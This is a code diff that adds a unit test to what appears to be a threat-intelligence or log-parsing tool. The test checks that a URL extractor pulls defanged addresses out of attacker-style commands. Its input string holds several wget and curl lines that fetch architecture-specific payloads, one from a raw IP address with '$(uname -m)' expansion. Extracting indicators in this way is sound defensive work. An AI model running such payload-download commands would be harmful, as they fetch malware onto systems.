@@ -101,3 +101,20 @@ def test_payload_delivery_outcomes_hygiene_and_sessions(tmp_path):
     assert item["sha256"] == ["e" * 64]
     assert by_url["hxxps://example[.]net/part.sh"]["sha256"] == []
     assert not window_rows(state, TARGET + timedelta(days=7), "payload_delivery", 7)
+
+
+def test_shell_expansion_and_trailing_punctuation_in_urls():
+    from scripts.common import urls
+
+    assert urls(
+        r"wget http://5.189.149.171/f/brute/m/.16_$(uname -m); "
+        r"curl https://example.net/payload-${ARCH}; (wget https://example.org/file); "
+        r"wget https://example.com/file],. && wget ftp://example.com/file\$ARCH"
+    ) == {
+        "hxxp://5.189.149[.]171/f/brute/m/.16_",
+        "hxxps://example[.]net/payload-",
+        "hxxps://example[.]org/file",
+        "hxxps://example[.]com/file",
+        "fxp://example[.]com/file",
+    }
+    assert urls("curl http://[2606:4700::1111]") == {"hxxp://[2606:4700::1111]"}
